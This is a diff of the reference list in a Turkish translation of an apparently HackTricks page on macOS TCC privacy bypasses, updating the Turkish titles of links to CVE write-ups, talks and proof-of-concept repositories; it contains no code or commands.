+- [5] [Jamf Threat Labs - CVE-2024-44131: TCC atlatma yöntemi iCloud'dan veri çalıyor](https://www.jamf.com/blog/tcc-bypass-steals-data-from-icloud/)
 - [6] [SQLite - `test_sqllog.c` (SQLITE_ENABLE_SQLLOG ortam değişkenleri)](https://github.com/sqlite/sqlite/blob/master/src/test_sqllog.c)
-- [7] [Apple - DYLD ortam değişkenlerine izin verme entitlement'ı](https://developer.apple.com/documentation/bundleresources/entitlements/com.apple.security.cs.allow-dyld-environment-variables)
-- [8] [The Eclectic Light Company - Notarization: hardened runtime](https://eclecticlight.co/2021/01/07/notarization-the-hardened-runtime/)
-- [9] [XCSSET malware'ında Zero-Day TCC bypass keşfedildi](https://www.jamf.com/blog/zero-day-tcc-bypass-discovered-in-xcsset-malware/)
+- [7] [Apple - DYLD ortam değişkenlerine izin verme yetkisi](https://developer.apple.com/documentation/bundleresources/entitlements/com.apple.security.cs.allow-dyld-environment-variables)
+- [8] [The Eclectic Light Company - Noter tasdiki: güçlendirilmiş çalışma zamanı](https://eclecticlight.co/2021/01/07/notarization-the-hardened-runtime/)
+- [9] [XCSSET zararlı yazılımında sıfırıncı gün TCC atlatma yöntemi keşfedildi](https://www.jamf.com/blog/zero-day-tcc-bypass-discovered-in-xcsset-malware/)
 - [10] [OBTS v5.0: "Mac'inizde Olan Mac'inizde Kalır, Apple'ın iCloud'unda mı?!" - Wojciech Regula](https://www.youtube.com/watch?v=_6e2LhmxVc0)
 - [11] [Yeni macOS güvenlik açığı "powerdir", kullanıcı verilerine yetkisiz erişime yol açabilir](https://www.microsoft.com/en-us/security/blog/2022/01/10/new-macos-vulnerability-powerdir-could-lead-to-unauthorized-user-data-access/)
-- [12] [Home directory'yi değiştirip TCC'yi bypass etme, diğer adıyla CVE-2020-27937](https://wojciechregula.blog/post/change-home-directory-and-bypass-tcc-aka-cve-2020-27937/)
-- [13] [Müziği çalıp TCC'yi bypass etme, diğer adıyla CVE-2020-29621](https://wojciechregula.blog/post/play-the-music-and-bypass-tcc-aka-cve-2020-29621/)
-- [14] [Bir (Fire)fox nasıl soyulur](https://wojciechregula.blog/post/how-to-rob-a-firefox/)
-- [15] [CVE-2023-26818 - macOS'ta Telegram ile TCC'yi bypass etme](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/)
-- [16] [Kandji - Apple Güvenlik Açıklarını Ortaya Çıkarmak: diskarbitrationd ve storagekitd Denetimi, Bölüm 2](https://www.kandji.io/blog/macos-audit-story-part2)
-- [17] [Patrick Wardle - Objective by the Sea v2.0: Synthetic Clicks ve CoreGraphics Event Taps](https://objectivebythesea.org/v2/talks/OBTS_v2_Wardle.pdf)
-- [18] [breakpointHQ/TCC-ClickJacking - Proof of Concept](https://github.com/breakpointHQ/TCC-ClickJacking)
+- [12] [Ana dizini değiştirerek TCC'yi atlatma (CVE-2020-27937)](https://wojciechregula.blog/post/change-home-directory-and-bypass-tcc-aka-cve-2020-27937/)
+- [13] [Müzik çalarak TCC'yi atlatma (CVE-2020-29621)](https://wojciechregula.blog/post/play-the-music-and-bypass-tcc-aka-cve-2020-29621/)
+- [14] [Bir (Fire)fox'u nasıl soyarız](https://wojciechregula.blog/post/how-to-rob-a-firefox/)
+- [15] [CVE-2023-26818 - macOS'ta Telegram kullanarak TCC'yi atlatma](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/)
+- [16] [Kandji - Apple Güvenlik Açıklarını Ortaya Çıkarma: diskarbitrationd ve storagekitd Denetimi, Bölüm 2](https://www.kandji.io/blog/macos-audit-story-part2)
+- [17] [Patrick Wardle - Objective by the Sea v2.0: Sentetik Tıklamalar ve CoreGraphics Olay Kancaları](https://objectivebythesea.org/v2/talks/OBTS_v2_Wardle.pdf)
+- [18] [breakpointHQ/TCC-ClickJacking - Kavram Kanıtı](https://github.com/breakpointHQ/TCC-ClickJacking)
 - [19] [Stack Overflow - OS X'te ortam değişkenlerini ayarlama](https://stackoverflow.com/questions/135688/setting-environment-variables-on-os-x/3756686#3756686)
-- [20] [theevilbit - CVE-2020-9771: mount_apfs TCC bypass ve privilege escalation](https://theevilbit.github.io/posts/cve_2020_9771/)
-- [21] [theevilbit - CVE-2021-30808: TCC veritabanının üzerine mount ederek TCC bypass](https://theevilbit.github.io/posts/cve-2021-30808/)
-- [22] [macOS Gizlilik Mekanizmalarınızı Bypass Etmenin 20'den Fazla Yolu](https://www.youtube.com/watch?v=W9GxnP8c8FU)
-- [23] [TCC'ye Karşı Ezici Zafer - macOS Gizlilik Mekanizmalarınızı Bypass Etmenin 20'den Fazla YENİ Yolu](https://www.youtube.com/watch?v=a9hsxPdRxsY)
-- [24] [Spotlight'tan Apple Intelligence'a — macOS AI'ı besleyen verileri çalmak için 0day'i kötüye kullanma](https://objective-see.org/blog/blog_0x81.html)
+- [20] [theevilbit - CVE-2020-9771: mount_apfs ile TCC atlatma ve ayrıcalık yükseltme](https://theevilbit.github.io/posts/cve_2020_9771/)
+- [21] [theevilbit - CVE-2021-30808: TCC veritabanının üzerine bağlama yoluyla TCC'yi atlatma](https://theevilbit.github.io/posts/cve-2021-30808/)
+- [22] [macOS Gizlilik Mekanizmalarını Atlatmanın 20'den Fazla Yolu](https://www.youtube.com/watch?v=W9GxnP8c8FU)
+- [23] [TCC'ye Karşı Nakavt Zaferi - MacOS Gizlilik Mekanizmalarını Atlatmanın 20'den Fazla YENİ Yolu](https://www.youtube.com/watch?v=a9hsxPdRxsY)
+- [24] [Spotlight'tan Apple Intelligence'a — macOS yapay zekâsını besleyen verileri çalmak için bir 0day açığından yararlanma](https://objective-see.org/blog/blog_0x81.html)
 {{#include ../../../../../banners/hacktricks-training.md}}
